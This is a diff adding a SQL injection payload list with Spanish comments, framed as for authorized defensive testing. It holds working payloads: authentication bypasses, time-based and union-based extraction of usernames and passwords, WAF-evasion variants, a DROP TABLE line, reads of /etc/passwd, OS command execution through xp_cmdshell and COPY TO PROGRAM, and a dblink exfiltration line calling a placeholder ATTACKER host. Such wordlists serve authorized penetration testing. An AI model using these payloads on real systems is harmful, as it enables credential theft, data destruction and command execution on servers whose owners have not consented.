@@ -1,0 +1,93 @@
+# Payloads SQL Injection (uso defensivo — solo contra sistemas autorizados)
+
+# === ERROR-BASED ===
+'
+"
+\'
+\"
+'--
+'/*
+') OR ('1'='1
+' OR 1=1--
+" OR 1=1--
+' OR '1'='1
+admin'--
+admin'#
+admin'/*
+') OR 1=1--
+'or 1=1#
+'or 1=1/*
+'OR''='
+"OR""="
+
+# === MYSQL ERROR FORCED ===
+' AND 1=CONVERT(int, (SELECT @@version))--
+' AND EXTRACTVALUE(1, CONCAT(0x7e, (SELECT version())))--
+' AND UPDATEXML(1, CONCAT(0x7e, (SELECT version())), 1)--
+'+(SELECT 0 FROM (SELECT(SLEEP(0)))A)+'
+
+# === TIME-BASED BLIND ===
+'; SELECT SLEEP(5)--
+'; WAITFOR DELAY '0:0:5'--
+' OR SLEEP(5)--
+' AND IF(1=1, SLEEP(3), 0)--
+1) AND SLEEP(3)-- -
+'; SELECT pg_sleep(5)--
+'); SELECT pg_sleep(5)--
+
+# === BOOLEAN BLIND ===
+' AND 1=1--
+' AND 1=2--
+' AND (SELECT SUBSTRING(@@version,1,1))='5'--
+' AND (SELECT COUNT(*) FROM users)>0--
+
+# === UNION-BASED (probar nº columnas con ORDER BY o NULL) ===
+' ORDER BY 1--
+' ORDER BY 2--
+' ORDER BY 10--
+' UNION SELECT NULL--
+' UNION SELECT NULL,NULL--
+' UNION SELECT NULL,NULL,NULL--
+' UNION SELECT 1,2,3--
+' UNION SELECT username,password,email FROM users--
+' UNION SELECT table_name,column_name,3 FROM information_schema.columns--
+' UNION SELECT user,password,3 FROM mysql.user--
+' UNION SELECT 1,LOAD_FILE('/etc/passwd'),3--
+
+# === BYPASS DE FILTROS ===
+'/**/OR/**/1=1--
+'%20OR%201=1--
+'+OR+1=1--
+'%0aOR%0a1=1--
+%27%20OR%201=1--
+%2527%20OR%201=1--
+0x27 OR 1=1
+char(39)|| OR 1=1
+' oR '1'='1
+'/*!50000OR*/'1'='1
+
+# === BYPASS WAF COMÚN ===
+'/*!50000UNION*/ /*!50000SELECT*/ user,password FROM users
+' UNION//SELECT//1,2,3--
+' UNION ALL SELECT 1,2,3--
+
+# === SECOND-ORDER (almacenar luego ejecutar) ===
+admin'+--
+test'; DROP TABLE x;--
+
+# === MSSQL ===
+'; EXEC xp_cmdshell 'whoami'--
+'; EXEC sp_executesql N'SELECT 1'--
+
+# === POSTGRES ===
+'; SELECT pg_read_file('/etc/passwd')--
+'; COPY (SELECT '') TO PROGRAM 'id'--
+
+# === EXFIL CSPADERIVADO (PostgreSQL out-of-band) ===
+'; SELECT * FROM dblink('host=ATTACKER user=u password=p dbname=x', 'SELECT version()')--
+
+# Notas:
+# - Empezar siempre por error-based simple (')
+# - Confirmar con time-based si error-based no muestra señales
+# - Documentar cada payload usado y respuesta
+# - Si confirmado: detener explotación y reportar
